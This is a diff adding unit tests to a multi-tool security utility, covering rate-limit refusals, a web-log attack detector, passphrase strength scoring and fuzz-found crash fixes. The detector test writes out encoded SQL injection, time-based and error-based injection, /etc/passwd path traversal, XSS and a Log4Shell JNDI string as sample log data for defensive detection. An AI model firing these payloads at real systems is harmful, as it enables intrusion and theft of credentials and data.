@@ -767,6 +767,13 @@ class TestWebServer(unittest.TestCase):
             base = self.start()
             codes = [self.req(base + "/api/meta")[0] for _ in range(7)]
             self.assertEqual(codes, [200] * 5 + [429] * 2)
+            st, h, body = self.req(base + "/api/meta")             # an API refusal is JSON, so the page can show the reason
+            self.assertEqual((st, json.loads(body)), (429, {"error": "Too many requests; wait a minute."}))
+            self.assertIn("application/json", h.get("Content-Type"))
+            self.assertEqual(h.get("Retry-After"), "60")
+        page = dork.web_route("/")[2].decode()
+        self.assertIn("async function jsonOf(r", page)               # …and reads a plain-text refusal as the message, too
+        self.assertIn("&& !waitLong(r)", page)                       # no automatic retry when told to wait a minute
 
     def test_proxy_headers_only_when_trusted(self):
         import threading
@@ -1121,6 +1128,24 @@ class TestWebLog(unittest.TestCase):
         self.assertIn("Scanner / tool user-agent", types)
         self.assertEqual(types["SQL injection"]["level"], "high")
         self.assertEqual(types["SQL injection"]["ips"][0]["value"], "10.0.0.9")
+
+    def test_encoded_attacks_as_real_logs_record_them(self):
+        line = '203.0.113.{n} - - [10/Oct/2024:13:55:36 +0000] "GET {p} HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        cases = {"/item.php?id=1%20UNION%20SELECT%20password%20FROM%20users": "SQL injection",
+                 "/item.php?id=1+UNION+ALL+SELECT+NULL,NULL--": "SQL injection",
+                 "/item.php?id=1/**/UNION/**/SELECT/**/1": "SQL injection",
+                 "/item.php?id=1%27%20AND%20extractvalue(1,concat(0x7e,@@version))--": "SQL injection",
+                 "/q?x=1;WAITFOR%20DELAY%20%270:0:5%27--": "SQL injection",
+                 "/static/%252e%252e%252f%252e%252e%252fetc%252fpasswd": "Path traversal / LFI",       # encoded twice
+                 "/search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E": "Cross-site scripting (XSS)",
+                 "/x?u=%24%7Bjndi%3Aldap%3A%2F%2Fevil%2Fa%7D": "Log4Shell / JNDI"}
+        for n, (path, want) in enumerate(cases.items()):
+            types = [f["type"] for f in dork.parse_web_log(line.format(n=n, p=path))["findings"]]
+            self.assertIn(want, types, path)
+        for path in ("/news/european-union-selection-2024", "/blog/selecting-a-union-rep", "/a%2Fb%3Fc%3Dd", "/%ff%fe%00x"):
+            self.assertEqual(dork.parse_web_log(line.format(n=1, p=path))["findings"], [], path)
+        d = dork.parse_web_log(line.format(n=9, p="/item.php?id=1%20UNION%20SELECT%201"))
+        self.assertIn("%20UNION%20SELECT", d["findings"][0]["sample"], "the sample stays as it was logged")
 
     def test_top_ips(self):
         d = dork.parse_web_log(self.LOG)
@@ -3303,8 +3328,15 @@ class TestMoreTools(unittest.TestCase):
         self.assertEqual(dork.password_strength("password")["score"], 0)
         self.assertEqual(dork.password_strength("qwerty1990")["score"], 0)
         self.assertEqual(dork.password_strength("Jelszo")["score"], 0)       # "jelszo" is common
-        strong = dork.password_strength("Korte-Alma-Bicikli-42!")
-        self.assertEqual(strong["score"], 4); self.assertEqual(strong["notes"], [])
+        strong = dork.password_strength("Korte-Alma-Bicikli-42!")       # three words: rated as words (≈63 bits), not as 22 letters
+        self.assertEqual((strong["score"], strong["bits"]), (3, 62.6))
+        self.assertIn("passphrase of 3 words", strong["notes"][0])
+        for pw, score in (("correct horse battery staple", 0), ("árvíztűrő tükörfúrógép", 0),   # famous: in every cracking list
+                          ("Elephant2024!", 0), ("Summer1999Dog!", 1),           # a word + a year + a symbol is what rules try first
+                          ("piano yellow castle river", 3),                     # four random words ≈ 62 bits, not 140
+                          ("xkqzvmtb", 2), ("9f8G!kq2@Lm#4Zx", 4)):             # random characters keep the per-character estimate
+            self.assertEqual(dork.password_strength(pw)["score"], score, pw)
+        self.assertLess(dork.password_strength("piano yellow castle river")["bits"], 70)
         self.assertEqual(dork.password_strength("")["label"], "empty")
         self.assertTrue(any("year" in n for n in dork.password_strength("Viktor#1987xyz")["notes"]))
         self.assertTrue(any("sequence" in n for n in dork.password_strength("Zk!abcd9Qp")["notes"]))
@@ -5152,6 +5184,36 @@ class TestTimeMachine(unittest.TestCase):
                                   _get=lambda url, **k: (seen.append(url), (b'{"features": []}', None))[1])
             self.assertNotIn("error", r, label)
             self.assertIn(f"maxradiuskm={radius}", seen[0], label)
+
+
+class TestFuzzFinds(unittest.TestCase):
+    """Inputs that the mass fuzz run (tests/fuzz_all.py, millions of cases) found to crash or break a rule; each stays fixed."""
+
+    def test_broken_punycode_does_not_crash(self):
+        for text in (":é... --- ...xn--999999999999999999999ftp://<-+02:00site:8FVXF2XR+53HUN",
+                     "visit xn--1700000000000000000175928847299117063.com now"):
+            dork.inspect_text(text)                                   # OverflowError inside the idna codec before
+            self.assertEqual(dork.web_route("/api/textinspect?text=" + urllib.parse.quote(text))[0], 200)
+        flags = dork.analyze_url("http://xn--999999999999999999999.com/")["flags"]
+        self.assertIn(("warn", "Punycode domain; it displays as: xn--999999999999999999999.com"), flags)
+
+    def test_hungarian_iban_with_a_letter(self):
+        for bad in ("HU42a 1e309175928847299117063", "HU42 1177 30A6 1111 1018 0000 0000"):
+            r = dork.iban_check(bad)                                  # ValueError in the 9-7-3-1 check before
+            self.assertFalse(r["valid"], bad)
+            self.assertIn("only digits", " ".join(r["notes"]))
+            self.assertEqual(dork.web_route("/api/iban?q=" + urllib.parse.quote(bad))[0], 200)
+        self.assertTrue(dork.iban_check("HU42 1177 3016 1111 1018 0000 0000")["valid"])
+
+    def test_catalog_magnitudes_stay_in_range_after_rounding(self):
+        import datetime
+        dork._QH_CACHE.clear()
+        feats = [{"id": f"us{i}", "properties": {"time": 1299822384120, "mag": m}, "geometry": {"coordinates": [142.0, 38.0, 10]}}
+                 for i, m in enumerate((-1.96, -1.94, 9.96, 10.46, 10.44))]
+        now = datetime.datetime(2026, 12, 18, tzinfo=datetime.timezone.utc)
+        r = dork.usgs_history("2011-03-09", "2011-03-19", -1, _now=now, _get=lambda url, **k: (json.dumps({"features": feats}).encode(), None))
+        dork._QH_CACHE.clear()
+        self.assertEqual(sorted(x[4] for x in r["q"]), [-1.9, 10.0, 10.4])   # -2.0 and 10.5 would leave the range
 
 
 class TestPhotoClue(unittest.TestCase):
